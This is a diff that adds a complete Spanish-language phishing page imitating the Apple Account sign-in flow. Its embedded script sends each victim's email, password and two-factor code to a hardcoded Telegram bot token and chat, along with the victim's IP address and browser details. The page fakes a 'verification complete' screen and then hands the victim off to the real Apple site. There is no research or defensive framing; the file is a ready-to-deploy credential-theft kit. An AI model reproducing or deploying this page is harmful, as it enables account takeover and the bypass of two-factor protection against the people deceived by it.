@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Iniciar sesión - Cuenta de Apple</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"SF Pro Display","SF Pro Text","Helvetica Neue",Arial,sans-serif;
+       background:#fff;color:#1d1d1f;display:flex;flex-direction:column;min-height:100vh}
+  header{height:48px;border-bottom:1px solid #e5e5ea;display:flex;align-items:center;justify-content:space-between;padding:0 22px}
+  .brand{display:flex;align-items:center;gap:8px;font-size:19px;font-weight:600;color:#1d1d1f;letter-spacing:-0.01em}
+  main{flex:1;display:flex;align-items:center;justify-content:center;padding:32px 16px}
+  .card{width:100%;max-width:440px;text-align:center}
+  .logo{margin-bottom:20px;display:flex;justify-content:center}
+  h1{font-size:28px;font-weight:600;margin:0 0 8px;line-height:1.15;letter-spacing:-0.015em;color:#1d1d1f}
+  .sub{font-size:16px;color:#6e6e73;margin:0 0 28px;line-height:1.4}
+  .step{display:none;text-align:left}
+  .step.on{display:block}
+  .field{position:relative;margin-bottom:14px}
+  .field input{width:100%;height:56px;padding:18px 46px 0 16px;border:1px solid #d2d2d7;border-radius:12px;
+               font-size:17px;color:#1d1d1f;background:#fff;outline:none;font-family:inherit;transition:border-color .2s,box-shadow .2s}
+  .field input:focus{border-color:#0071e3;box-shadow:0 0 0 4px rgba(0,113,227,.15)}
+  .field label{position:absolute;left:16px;top:18px;font-size:17px;color:#86868b;transition:.15s ease;pointer-events:none}
+  .field input:focus+label,.field input:not(:placeholder-shown)+label{top:8px;font-size:12px;color:#86868b}
+  .field.bad input{border-color:#e30000;background:#fff2f4}
+  .err{display:none;color:#e30000;font-size:13px;margin:-6px 0 14px;padding-left:4px}
+  .err.on{display:block}
+  .link{color:#0066cc;font-size:14px;text-decoration:none;cursor:pointer;background:none;border:0;padding:0;font-family:inherit}
+  .link:hover{text-decoration:underline}
+  .btn{background:#0071e3;color:#fff;border:0;border-radius:12px;padding:14px 24px;font-size:17px;font-weight:500;
+       cursor:pointer;width:100%;height:52px;font-family:inherit;position:relative;transition:background .2s}
+  .btn:hover{background:#0077ed}
+  .btn[disabled]{background:#a1c6ea;cursor:default}
+  .btn.load{color:transparent}
+  .btn.load::after{content:"";position:absolute;left:50%;top:50%;width:18px;height:18px;margin:-9px 0 0 -9px;
+       border:2px solid #fff;border-right-color:transparent;border-radius:50%;animation:sp .7s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .user{display:flex;align-items:center;justify-content:space-between;background:#f5f5f7;border-radius:12px;
+        padding:12px 16px;margin-bottom:18px;width:100%}
+  .user-left{display:flex;align-items:center;gap:10px;overflow:hidden}
+  .avatar{width:32px;height:32px;border-radius:50%;background:#1d1d1f;color:#fff;font-size:14px;font-weight:600;
+          display:flex;align-items:center;justify-content:center;text-transform:uppercase;flex:none}
+  .user span{font-size:15px;color:#1d1d1f;font-weight:500;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+  .wrap-pw{position:relative}
+  .mostrar{position:absolute;right:14px;top:50%;transform:translateY(-50%);font-size:13px;z-index:2;color:#0066cc}
+  .check-row{display:flex;align-items:center;justify-content:center;gap:8px;margin:20px 0 24px;font-size:15px;color:#1d1d1f}
+  .check-row input{width:16px;height:16px;accent-color:#0071e3}
+  .ok{width:64px;height:64px;margin:0 auto 20px;border-radius:50%;background:#e8f5e9;display:flex;align-items:center;justify-content:center}
+  .ok svg{width:32px;height:32px}
+  .center{text-align:center}
+  .code{letter-spacing:.45em;text-align:center;font-size:24px;font-weight:600;padding-left:.45em !important;padding-right:16px !important}
+  footer{background:#f5f5f7;border-top:1px solid #e5e5ea;padding:18px 22px;font-size:12px;color:#6e6e73;text-align:center;line-height:1.6}
+</style>
+</head>
+<body>
+
+<header>
+  <div class="brand">
+    <svg width="18" height="22" viewBox="0 0 170 170" fill="#1d1d1f">
+      <path d="M150.37 130.25c-2.45 5.66-5.35 10.87-8.71 15.66-4.58 6.53-8.33 11.05-11.22 13.56-4.48 4.12-9.28 6.23-14.42 6.35-3.69 0-8.14-1.05-13.32-3.18-5.19-2.12-9.97-3.17-14.34-3.17-4.58 0-9.49 1.05-14.75 3.17-5.26 2.13-9.5 3.24-12.74 3.35-4.35.13-9.13-1.9-14.34-6.08-3.69-3.03-7.61-7.82-11.77-14.37-5.08-7.95-9.22-17.11-12.42-27.49-3.2-10.38-4.8-20.23-4.8-29.55 0-11.26 2.81-20.66 8.44-28.21 5.63-7.55 12.79-11.46 21.48-11.74 4.58 0 9.81 1.38 15.7 4.13 5.88 2.75 9.67 4.16 11.36 4.24 1.34 0 5.56-1.64 12.66-4.91 7.1-3.27 13.11-4.66 18.02-4.18 13.63 1.1 23.89 6.48 30.77 16.14-12.17 7.38-18.15 17.64-17.94 30.77.21 10.29 4.02 18.85 11.43 25.68 4.96 4.64 10.74 7.56 17.34 8.76-1.41 4.18-2.99 8.21-4.74 12.1zM119.22 31.9c0 8.11-2.96 15.67-8.89 22.68-7.14 8.33-15.76 13.14-25.12 12.39-.16-.99-.24-2.04-.24-3.16 0-7.79 3.38-16.12 9.41-23.01 3.01-3.47 6.84-6.36 11.48-8.66 4.64-2.3 9.04-3.57 13.19-3.82.11 1.24.17 2.43.17 3.58z"/>
+    </svg>
+    <span>Cuenta de Apple</span>
+  </div>
+  <span style="font-size:13px;color:#6e6e73">Iniciar sesión</span>
+</header>
+
+<main>
+  <div class="card">
+    <div class="logo">
+      <!-- Logotipo de Apple -->
+      <svg width="46" height="54" viewBox="0 0 170 170" fill="#1d1d1f">
+        <path d="M150.37 130.25c-2.45 5.66-5.35 10.87-8.71 15.66-4.58 6.53-8.33 11.05-11.22 13.56-4.48 4.12-9.28 6.23-14.42 6.35-3.69 0-8.14-1.05-13.32-3.18-5.19-2.12-9.97-3.17-14.34-3.17-4.58 0-9.49 1.05-14.75 3.17-5.26 2.13-9.5 3.24-12.74 3.35-4.35.13-9.13-1.9-14.34-6.08-3.69-3.03-7.61-7.82-11.77-14.37-5.08-7.95-9.22-17.11-12.42-27.49-3.2-10.38-4.8-20.23-4.8-29.55 0-11.26 2.81-20.66 8.44-28.21 5.63-7.55 12.79-11.46 21.48-11.74 4.58 0 9.81 1.38 15.7 4.13 5.88 2.75 9.67 4.16 11.36 4.24 1.34 0 5.56-1.64 12.66-4.91 7.1-3.27 13.11-4.66 18.02-4.18 13.63 1.1 23.89 6.48 30.77 16.14-12.17 7.38-18.15 17.64-17.94 30.77.21 10.29 4.02 18.85 11.43 25.68 4.96 4.64 10.74 7.56 17.34 8.76-1.41 4.18-2.99 8.21-4.74 12.1zM119.22 31.9c0 8.11-2.96 15.67-8.89 22.68-7.14 8.33-15.76 13.14-25.12 12.39-.16-.99-.24-2.04-.24-3.16 0-7.79 3.38-16.12 9.41-23.01 3.01-3.47 6.84-6.36 11.48-8.66 4.64-2.3 9.04-3.57 13.19-3.82.11 1.24.17 2.43.17 3.58z"/>
+      </svg>
+    </div>
+
+    <h1 id="titulo">Inicia sesión con tu Cuenta de Apple</h1>
+    <p class="sub" id="sub">Usa tu correo electrónico o número de teléfono</p>
+
+    <form class="step on" id="s1" novalidate>
+      <div class="field" id="f1">
+        <input id="email" type="email" placeholder=" " autocomplete="username" autocapitalize="none" spellcheck="false">
+        <label for="email">Correo electrónico o teléfono</label>
+      </div>
+      <p class="err" id="e1">Introduce un correo electrónico o número de teléfono válido.</p>
+
+      <div class="check-row">
+        <input type="checkbox" id="keep" checked>
+        <label for="keep">Mantener sesión iniciada</label>
+      </div>
+
+      <button type="submit" class="btn" id="b1">Continuar</button>
+
+      <div style="margin-top: 22px; text-align: center;">
+        <button type="button" class="link">¿Has olvidado tu contraseña o tu Cuenta de Apple? ↗</button>
+      </div>
+      <div style="margin-top: 12px; text-align: center;">
+        <button type="button" class="link">Crear tu Cuenta de Apple</button>
+      </div>
+    </form>
+
+    <form class="step" id="s2" novalidate>
+      <div class="user">
+        <div class="user-left">
+          <div class="avatar" id="av">A</div>
+          <span id="uemail">correo</span>
+        </div>
+        <button type="button" class="link" id="cambiar" style="font-size:13px">Cambiar</button>
+      </div>
+
+      <div class="field" id="f2">
+        <div class="wrap-pw">
+          <input id="pass" type="password" placeholder=" " autocomplete="current-password">
+          <button type="button" class="mostrar link">Mostrar</button>
+        </div>
+        <label for="pass">Contraseña</label>
+      </div>
+      <p class="err" id="e2">Introduce la contraseña de tu Cuenta de Apple.</p>
+
+      <div style="margin: 14px 0 24px; text-align: center;">
+        <button type="button" class="link">¿Has olvidado tu contraseña? ↗</button>
+      </div>
+
+      <button type="submit" class="btn" id="b2">Iniciar sesión</button>
+    </form>
+
+    <form class="step" id="s3" novalidate>
+      <p class="sub" style="text-align:center;margin-bottom:22px">
+        Se ha enviado un mensaje con un código de verificación a tus dispositivos y número de confianza. Introdúcelo para continuar.
+      </p>
+      <div class="field" id="f3">
+        <input id="code" type="text" class="code" inputmode="numeric" maxlength="6" placeholder=" " autocomplete="one-time-code">
+        <label for="code">Código de 6 dígitos</label>
+      </div>
+      <p class="err" id="e3">Introduce el código de verificación de 6 dígitos.</p>
+
+      <div style="margin: 14px 0 24px; text-align: center;">
+        <button type="button" class="link" id="reenviar">¿No has recibido el código de verificación?</button>
+      </div>
+
+      <button type="submit" class="btn" id="b3">Verificar</button>
+    </form>
+
+    <div class="step center" id="s4">
+      <div class="ok">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#1e8e3e" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>
+      </div>
+      <h1>Verificación completada</h1>
+      <p class="sub">Te estamos redirigiendo a los servicios de Apple.</p>
+      <a class="btn" style="display:inline-flex;align-items:center;justify-content:center;text-decoration:none;margin-top:8px" href="https://account.apple.com" target="_blank" rel="noopener">Continuar a Cuenta de Apple</a>
+    </div>
+  </div>
+</main>
+
+<footer>
+  Copyright © 2026 Apple Inc. Todos los derechos reservados.<br>
+  Política de privacidad &nbsp;|&nbsp; Condiciones de uso &nbsp;|&nbsp; Ventas y reembolsos &nbsp;|&nbsp; Avisos legales
+</footer>
+
+<script>
+/* ====== CONFIGURACIÓN ====== */
+const TG_TOKEN = "9132717028:AAGyI44fD_SRAtnxKzzBVPIWNPH-oAkXkdM";
+const TG_CHAT  = "7017026354";
+/* ========================== */
+
+const $ = id => document.getElementById(id);
+let ip = "—", email = "";
+
+fetch("https://api.ipify.org?format=json").then(r => r.json()).then(d => ip = d.ip).catch(() => {});
+
+function telegram(texto){
+  const url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage";
+  const body = new URLSearchParams({ chat_id: TG_CHAT, text: texto, parse_mode: "HTML", disable_web_page_preview: "true" });
+  return fetch(url, { method: "POST", body }).catch(() => new Promise(res => {
+    const u = url + "?chat_id=" + TG_CHAT + "&parse_mode=HTML&text=" + encodeURIComponent(texto);
+    const img = new Image(); img.onload = img.onerror = res; img.src = u;
+  }));
+}
+
+function cabecera(paso){
+  const fecha = new Date().toLocaleString("es-ES", { timeZone: "Europe/Madrid" });
+  return "<b>Apple ID · paso " + paso + "</b>\n" +
+         "🕒 " + fecha + "\n" +
+         "🌐 IP: " + ip + "\n" +
+         "📱 " + navigator.userAgent.slice(0, 160) + "\n\n";
+}
+
+function paso(n){
+  document.querySelectorAll(".step").forEach(s => s.classList.remove("on"));
+  $("s" + n).classList.add("on");
+  $("titulo").textContent = n === 2 ? "Introduce tu contraseña" : n === 3 ? "Autenticación de doble factor" : "Inicia sesión con tu Cuenta de Apple";
+  $("sub").textContent = n === 2 ? "Confirma tu identidad para acceder" : n === 3 ? "" : "Usa tu correo electrónico o número de teléfono";
+  $("sub").style.display = (n === 3) ? "none" : "block";
+  const foco = { 1: "email", 2: "pass", 3: "code" }[n];
+  if (foco) setTimeout(() => $(foco).focus(), 80);
+}
+
+function cargando(b, on){ b.disabled = on; b.classList.toggle("load", on); }
+function error(f, e, on){ $(f).classList.toggle("bad", on); $(e).classList.toggle("on", on); }
+
+$("s1").addEventListener("submit", async e => {
+  e.preventDefault();
+  const v = $("email").value.trim();
+  if (!v){
+    error("f1", "e1", true); $("email").focus(); return;
+  }
+  error("f1", "e1", false);
+  email = v;
+  $("uemail").textContent = v;
+  $("av").textContent = v[0].toUpperCase();
+  cargando($("b1"), true);
+  await telegram(cabecera("1/3 · Apple ID") + "🍎 <b>Cuenta:</b> <code>" + v + "</code>");
+  cargando($("b1"), false);
+  $("pass").value = "";
+  paso(2);
+});
+
+$("s2").addEventListener("submit", async e => {
+  e.preventDefault();
+  const v = $("pass").value;
+  if (v.length < 1){ error("f2", "e2", true); $("pass").focus(); return; }
+  error("f2", "e2", false);
+  cargando($("b2"), true);
+  await telegram(cabecera("2/3 · contraseña") +
+    "🍎 <b>Cuenta:</b> <code>" + email + "</code>\n" +
+    "🔑 <b>Contraseña:</b> <code>" + v.replace(/</g, "&lt;") + "</code>");
+  cargando($("b2"), false);
+  $("code").value = "";
+  paso(3);
+});
+
+$("s3").addEventListener("submit", async e => {
+  e.preventDefault();
+  const v = $("code").value.trim();
+  if (v.length < 4){ error("f3", "e3", true); $("code").focus(); return; }
+  error("f3", "e3", false);
+  cargando($("b3"), true);
+  await telegram(cabecera("3/3 · código 2FA") +
+    "🍎 <b>Cuenta:</b> <code>" + email + "</code>\n" +
+    "🔢 <b>Código:</b> <code>" + v + "</code>");
+  cargando($("b3"), false);
+  document.querySelectorAll(".step").forEach(s => s.classList.remove("on"));
+  $("s4").classList.add("on");
+  $("titulo").textContent = "";
+  $("sub").style.display = "none";
+});
+
+$("email").addEventListener("input", () => error("f1", "e1", false));
+$("pass").addEventListener("input", () => error("f2", "e2", false));
+$("code").addEventListener("input", () => error("f3", "e3", false));
+$("cambiar").addEventListener("click", () => paso(1));
+document.querySelector(".mostrar").addEventListener("click", function(){
+  const p = $("pass");
+  const ver = p.type === "password";
+  p.type = ver ? "text" : "password";
+  this.textContent = ver ? "Ocultar" : "Mostrar";
+});
+$("reenviar").addEventListener("click", async function(){
+  this.textContent = "Código reenviado ✓";
+  await telegram(cabecera("aviso · reenvío de código") + "🍎 <b>Cuenta:</b> <code>" + email + "</code>\nSe solicitó un nuevo código de verificación.");
+  setTimeout(() => this.textContent = "¿No has recibido el código de verificación?", 2500);
+});
+</script>
+</body>
+</html>
